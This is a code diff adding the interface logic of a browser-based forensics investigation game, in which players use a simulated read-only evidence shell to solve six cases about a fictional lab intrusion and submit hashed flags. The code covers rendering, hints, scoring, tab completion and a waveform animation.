+    b.className='chip'+(i===state.cur?' on':'')+(done?' done':'')+(ok?'':' lock');
+    b.textContent=done?'\u2713 '+(i+1):String(i+1);
+    b.setAttribute('aria-label','Case '+(i+1)+', '+L.title+(done?', solved':ok?'':', locked'));
+    b.onclick=()=>{if(!ok){toast('Solve case '+i+' first.');return;}state.cur=i;save();renderAll();resetTerm();};
+    nav.appendChild(b);});}
+function renderBrief(){
+  const L=cur(),pts=state.solved[L.id],b=$('brief');
+  let h='<h2>'+esc(L.title)+'</h2><p class="meta">Case '+(state.cur+1)+' of '+LEVELS.length+', '+L.tier.toLowerCase()+'</p>'+
+    L.story.map(p=>'<p>'+p+'</p>').join('')+'<p class="goal">'+esc(L.goal)+'</p>';
+  if(pts){h+='<div class="solved"><strong>Solved. +'+pts+' points.</strong><p>'+esc(L.learn)+'</p><button class="btn primary" id="nextBtn">'+
+    (state.cur<LEVELS.length-1?'Next case':'Read the final report')+'</button></div>';}
+  b.innerHTML=h;
+  const nb=$('nextBtn');
+  if(nb)nb.onclick=()=>{if(state.cur<LEVELS.length-1){state.cur++;save();renderAll();resetTerm();window.scrollTo(0,0);}else finale();};}
+function renderHints(){
+  const L=cur(),n=state.hints[L.id]||0,done=!!state.solved[L.id];
+  $('hints').innerHTML=L.hints.slice(0,n).map((t,i)=>'<p><b>Hint '+(i+1)+'.</b> '+md(t)+'</p>').join('');
+  const hb=$('hintBtn');
+  hb.disabled=done||n>=L.hints.length;
+  hb.textContent=done?'Hints':n>=L.hints.length?'No more hints':'Hint '+(n+1)+' of '+L.hints.length+' (-15 pts)';}
+function renderScore(){
+  $('score').innerHTML='<b>'+total()+'</b>'+solvedCount()+' of '+LEVELS.length+' solved';
+  const pct=Math.round(100*solvedCount()/LEVELS.length);
+  $('sigpct').textContent='Signal '+pct+'% decoded';
+  $('sigstate').textContent=pct===0?'noise':pct<50?'fragments':pct<100?'weak carrier':'clear';}
+function renderAll(){renderNav();renderBrief();renderHints();renderScore();fmsg.textContent='';fmsg.className='';flagIn.value='';
+  if(typeof wake!=='undefined')wake();else needsDraw=true;}
+
+function runCmd(){
+  const v=cmdIn.value.trim();if(!v)return;
+  hist.push(v);hi=hist.length;
+  print('$ '+v,'echo');cmdIn.value='';
+  const r=runLine(v,cur().files);
+  if(r.clear){out.innerHTML='';}
+  else if(r.err)print(r.err,'err');
+  else if(r.out!=='')print(r.out);
+  cmdIn.focus();}
+function tabComplete(){
+  const v=cmdIn.value,m=v.match(/(\S*)$/),part=m?m[1]:'';
+  const names=Object.keys(cur().files).filter(n=>n.startsWith(part)&&(n[0]!=='.'||part[0]==='.'));
+  if(names.length===1)cmdIn.value=v.slice(0,v.length-part.length)+names[0]+' ';
+  else if(names.length>1)print(names.join('  '),'dim');
+  cmdIn.focus();}
+function insert(w){const v=cmdIn.value;cmdIn.value=v+(v&&!v.endsWith(' ')?' ':'')+w+' ';cmdIn.focus();}
+
+out.addEventListener('click',e=>{
+  const t=e.target.closest('.tk');if(!t)return;
+  if(String(window.getSelection()).length)return;
+  const w=t.textContent.replace(/^['"(]+|['",;:)]+$/g,'');if(w)insert(w);});
+cmdIn.addEventListener('keydown',e=>{
+  if(e.key==='Enter'){e.preventDefault();runCmd();}
+  else if(e.key==='ArrowUp'){e.preventDefault();histMove(-1);}
+  else if(e.key==='ArrowDown'){e.preventDefault();histMove(1);}
+  else if(e.key==='Tab'){e.preventDefault();tabComplete();}});
+function histMove(d){if(!hist.length)return;hi=Math.max(0,Math.min(hist.length,hi+d));cmdIn.value=hi===hist.length?'':hist[hi];}
+$('run').onclick=runCmd;
+const KEYS=[['|','|'],["'","'"],['"','"'],['-','-'],['.','.'],['/','/'],['=','=']];
+(function(){const k=$('keys');
+  KEYS.forEach(p=>{const b=document.createElement('button');b.textContent=p[0];b.setAttribute('aria-label','insert '+p[0]);
+    b.onclick=()=>{cmdIn.value+=p[1];cmdIn.focus();};k.appendChild(b);});
+  [['Tab',tabComplete],['\u2191',()=>histMove(-1)],['\u2193',()=>histMove(1)],['Clear',()=>{out.innerHTML='';cmdIn.focus();}]].forEach(p=>{
+    const b=document.createElement('button');b.textContent=p[0];b.style.fontFamily='inherit';b.onclick=p[1];k.appendChild(b);});})();
+
+function submitFlag(){
+  const raw=flagIn.value,n=normFlag(raw);if(!n)return;
+  const L=cur();
+  if(cyrb53(n)===L.h){
+    const pts=Math.max(25,100-15*(state.hints[L.id]||0));
+    state.solved[L.id]=Math.max(pts,state.solved[L.id]||0);save();boost=1;renderAll();
+    fmsg.textContent='Correct. Signal '+Math.round(100*solvedCount()/LEVELS.length)+'% decoded.';fmsg.className='ok';
+    toast('Case solved');window.scrollTo({top:0});
+    if(solvedCount()===LEVELS.length)setTimeout(finale,1200);
+  }else{
+    fmsg.textContent=n.startsWith('blk{')?'That is not the flag. Check the exact text between the braces.':'Flags look like BLK{...}. Wrap your answer in that.';
+    fmsg.className='bad';flagIn.classList.remove('shake');void flagIn.offsetWidth;flagIn.classList.add('shake');}}
+$('submit').onclick=submitFlag;
+flagIn.addEventListener('keydown',e=>{if(e.key==='Enter'){e.preventDefault();submitFlag();}});
+
+$('hintBtn').onclick=()=>{const L=cur(),n=state.hints[L.id]||0;if(n>=L.hints.length||state.solved[L.id])return;
+  state.hints[L.id]=n+1;save();renderHints();};
+$('cheatBtn').onclick=()=>{
+  overlay('<h2>Commands</h2><pre>'+esc(CMDS.help())+'</pre><p><b>Useful in this case</b></p><pre>'+esc(cur().cmds)+'</pre><p>Tap any word in the output to paste it into the prompt. The Tab key button completes file names.</p><p>This is an evidence shell, not a full Linux environment: each command covers the options used in these cases, not every flag a real system supports, there is no filesystem outside the current case\'s files, and redirects (<code>&gt;</code>) are disabled because the bundle is read-only.</p><button class="btn primary" id="ovx">Back to the case</button>');
+  $('ovx').onclick=closeOverlay;};
+$('resetBtn').onclick=()=>{if(!confirm('Erase all progress and start over?'))return;
+  state={cur:0,solved:{},hints:{},seen:true};save();renderAll();resetTerm();window.scrollTo(0,0);};
+
+function intro(){
+  overlay('<h2>The last signal</h2>'+
+  '<p>Halcyon Array Research is a small radio-astronomy lab: eleven staff and one server rack. Last Saturday at 02:19 its monitoring system, Watchtower, raised a single alert and then stopped itself.</p>'+
+  '<p>You are the independent investigator they hired. You have a bundle of evidence pulled from the network and a read-only shell. There are six cases, each ending in a flag shaped like <code>BLK{...}</code>.</p>'+
+  '<p>Watchtower says the intruder\'s final act was a transmission. Find out who it was, how they got in, and what they said.</p>'+
+  '<p>The shell below is a simplified evidence shell built for this bundle, not a full Linux environment. Tap Commands any time for what it supports.</p>'+
+  '<button class="btn primary" id="ovx">Open the evidence bundle</button>');
+  $('ovx').onclick=()=>{state.seen=true;save();closeOverlay();cmdIn.focus();};}
+function finale(){
+  const t=total(),max=LEVELS.length*100;
+  const rank=t>=max*0.92?'Signal ghost':t>=max*0.75?'Senior investigator':t>=max*0.5?'Analyst':'Rookie';
+  overlay('<h2>Case closed</h2><p>Watchtower\'s alert is resolved. The intruder came in through a guessed backup password, planted a web shell, hid a cron job, beaconed from one lab workstation, and signed off with a message you decoded.</p>'+
+  '<p><b>Score '+t+' of '+max+'.</b> Rank: '+rank+'.</p>'+
+  '<button class="btn primary" id="ovx">Close</button> <button class="btn" id="ovr">Play again</button>');
+  $('ovx').onclick=closeOverlay;
+  $('ovr').onclick=()=>{state={cur:0,solved:{},hints:{},seen:true};save();closeOverlay();renderAll();resetTerm();window.scrollTo(0,0);};}
+
+/* signal strip */
+const cv=$('wave'),cx=cv.getContext('2d');
+let W=0,H=0,dpr=1,shown=0,boost=0,needsDraw=true,last=0;
+const reduce=window.matchMedia&&matchMedia('(prefers-reduced-motion: reduce)').matches;
+let paused=reduce,looping=false;
+function wake(){if(paused){draw(performance.now());return;}
+  needsDraw=true;if(!looping)requestAnimationFrame(loop);}
+function setPaused(p){paused=p;const b=$('pauseBtn');b.setAttribute('aria-pressed',String(p));b.textContent=p?'Resume':'Pause';wake();}
+$('pauseBtn').onclick=()=>setPaused(!paused);
+setPaused(paused);
+function fit(){dpr=Math.min(window.devicePixelRatio||1,2);const r=cv.getBoundingClientRect();W=Math.round(r.width*dpr);H=Math.round(r.height*dpr);cv.width=W;cv.height=H;needsDraw=true;}
+let frozenPh=0,frameN=0;
+const seeded=new URLSearchParams(location.search).get('seed');
+const noiseRand=seeded===null?Math.random:mulberry32((cyrb53(seeded)>>>0)||1);
+function draw(t){
+  const target=solvedCount()/LEVELS.length;
+  if(!paused){shown+=(target-shown)*0.05;boost*=0.94;}else{shown=target;}
+  const p=Math.min(1,shown+boost*0.12);
+  cx.clearRect(0,0,W,H);
+  cx.strokeStyle='#223a46';cx.lineWidth=dpr;
+  for(let i=1;i<10;i++){const x=W*i/10;cx.beginPath();cx.moveTo(x,0);cx.lineTo(x,H);cx.stroke();}
+  cx.beginPath();cx.moveTo(0,H/2);cx.lineTo(W,H/2);cx.stroke();
+  const clean=p>=0.995;
+  cx.strokeStyle=clean?'#78d4b8':'#ffb020';cx.lineWidth=2*dpr;cx.lineJoin='round';cx.beginPath();
+  if(!paused){frameN++;frozenPh=seeded===null?t/650:frameN*(33/650);}
+  const ph=frozenPh,amp=H*0.4;
+  for(let x=0;x<=W;x+=2*dpr){
+    const u=x/W;
+    const sig=Math.sin(u*20+ph)*(0.08+0.92*p);
+    let n=paused?0:(noiseRand()-0.5)*2*(1-p);
+    if(!clean&&!paused&&noiseRand()<0.025*(1-p))n+=(noiseRand()-0.5)*2.4;
+    const y=H/2-amp*Math.max(-1,Math.min(1,sig+n));
+    x===0?cx.moveTo(x,y):cx.lineTo(x,y);}
+  cx.stroke();
+  needsDraw=Math.abs(target-shown)>0.002||boost>0.01;}
+function loop(t){
+  looping=true;
+  if(paused){looping=false;return;}
+  if(document.hidden){looping=false;return;}
+  if(t-last>33){last=t;draw(t);}
+  if(needsDraw)requestAnimationFrame(loop);
+  else looping=false;}
+document.addEventListener('visibilitychange',()=>{if(!document.hidden)wake();});
+window.addEventListener('resize',()=>{fit();wake();});
+
+renderAll();resetTerm();fit();wake();
+if(!state.seen)intro();
+})();
+</script>
+</body>
+</html>
